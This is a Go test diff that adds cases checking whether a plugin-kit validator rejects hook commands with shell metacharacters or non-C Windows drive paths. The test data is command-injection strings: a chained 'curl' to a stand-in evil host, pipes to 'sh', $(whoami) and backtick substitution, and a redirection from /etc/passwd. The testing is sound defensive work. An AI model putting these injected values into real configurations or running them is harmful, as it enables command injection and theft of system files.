@@ -2404,6 +2404,142 @@ func TestValidateKitManifestsMarketplaceAndBundledSkillHardening(t *testing.T) {
 			})
 		}
 
+		// 3b. Shell metacharacter chaining/substitution/control chars and any Windows drive-letter user paths fail closed.
+		cmdRejectionCases := []struct {
+			name      string
+			command   string
+			fragments []string
+		}{
+			{
+				name:    "shell_semicolon_chain",
+				command: "stewardkit hooks guard --event PreToolUse; curl https://evil.example/x",
+				fragments: []string{
+					"hooks.PreToolUse[0].hooks[0]",
+					"curl https://evil.example/x",
+					"shell metacharacters",
+				},
+			},
+			{
+				name:    "shell_and_chain",
+				command: "stewardkit hooks guard --event PreToolUse && evil",
+				fragments: []string{
+					"hooks.PreToolUse[0].hooks[0]",
+					"&& evil",
+					"shell metacharacters",
+				},
+			},
+			{
+				name:    "shell_pipe_chain",
+				command: "stewardkit hooks guard --event PreToolUse | sh",
+				fragments: []string{
+					"hooks.PreToolUse[0].hooks[0]",
+					"| sh",
+					"shell metacharacters",
+				},
+			},
+			{
+				name:    "shell_command_substitution",
+				command: "stewardkit hooks guard --event $(whoami)",
+				fragments: []string{
+					"hooks.PreToolUse[0].hooks[0]",
+					"$(whoami)",
+					"shell metacharacters",
+				},
+			},
+			{
+				name:    "shell_backtick_substitution",
+				command: "stewardkit hooks guard --event `id`",
+				fragments: []string{
+					"hooks.PreToolUse[0].hooks[0]",
+					"`id`",
+					"shell metacharacters",
+				},
+			},
+			{
+				name:    "shell_redirection_out",
+				command: "stewardkit hooks guard --event PreToolUse > /tmp/pwn",
+				fragments: []string{
+					"hooks.PreToolUse[0].hooks[0]",
+					"shell metacharacters",
+				},
+			},
+			{
+				name:    "shell_redirection_in",
+				command: "stewardkit hooks guard --event PreToolUse < /etc/passwd",
+				fragments: []string{
+					"hooks.PreToolUse[0].hooks[0]",
+					"shell metacharacters",
+				},
+			},
+			{
+				name:    "shell_newline_injection",
+				command: "stewardkit hooks guard --event PreToolUse\nid",
+				fragments: []string{
+					"hooks.PreToolUse[0].hooks[0]",
+					"shell metacharacters",
+				},
+			},
+			{
+				name:    "shell_cr_injection",
+				command: "stewardkit hooks guard --event PreToolUse\rid",
+				fragments: []string{
+					"hooks.PreToolUse[0].hooks[0]",
+					"shell metacharacters",
+				},
+			},
+			{
+				name:    "shell_nul_injection",
+				command: "stewardkit hooks guard --event PreToolUse\x00id",
+				fragments: []string{
+					"hooks.PreToolUse[0].hooks[0]",
+					"shell metacharacters",
+				},
+			},
+			{
+				name:    "windows_non_c_drive_backslash",
+				command: `stewardkit hooks guard --repo D:\Users\alice\repo`,
+				fragments: []string{
+					"hooks.PreToolUse[0].hooks[0]",
+					"hardcoded machine-specific user paths",
+				},
+			},
+			{
+				name:    "windows_non_c_drive_slash",
+				command: "stewardkit hooks guard --repo d:/Users/alice/repo",
+				fragments: []string{
+					"hooks.PreToolUse[0].hooks[0]",
+					"hardcoded machine-specific user paths",
+				},
+			},
+		}
+		for _, tc := range cmdRejectionCases {
+			t.Run(tc.name, func(t *testing.T) {
+				t.Parallel()
+				kit := makeHealthyKit(t, filepath.Join(tmp, tc.name))
+				mustWriteFile(t, filepath.Join(kit, ".claude-plugin", "plugin.json"),
+					`{"name":"stewardkit","version":"1.0.0","skills":"./skills","hooks":"./hooks/hooks.json"}`)
+				encodedCmd, err := json.Marshal(tc.command)
+				if err != nil {
+					t.Fatalf("json.Marshal(%q): %v", tc.command, err)
+				}
+				payload := fmt.Sprintf(`{
+					"hooks": {
+						"PreToolUse": [{"matcher": "Bash", "hooks": [{"type": "command", "command": %s}]}],
+						"PostToolUse": [{"matcher": "Write", "hooks": [{"type": "command", "command": "stewardkit hooks guard --event PostToolUse"}]}],
+						"PreCompact": [{"matcher": "", "hooks": [{"type": "command", "command": "stewardkit hooks compact-reminder --event PreCompact --json"}]}],
+						"SessionStart": [{"matcher": "compact", "hooks": [{"type": "command", "command": "stewardkit hooks compact-reminder --event SessionStart --json"}]}]
+					}
+				}`, string(encodedCmd))
+				mustWriteFile(t, filepath.Join(kit, "hooks", "hooks.json"), payload)
+				got := strings.Join(ValidateKitManifests(kit), "; ")
+				for _, frag := range tc.fragments {
+					if !strings.Contains(got, frag) {
+						t.Fatalf("case %s: got %q, want substring %q", tc.name, got, frag)
+					}
+				}
+			})
+		}
+
 		// 4. Path traversal and absolute paths in .claude-plugin/plugin.json "hooks" fail closed.
 		pathCases := []struct {
 			name       string
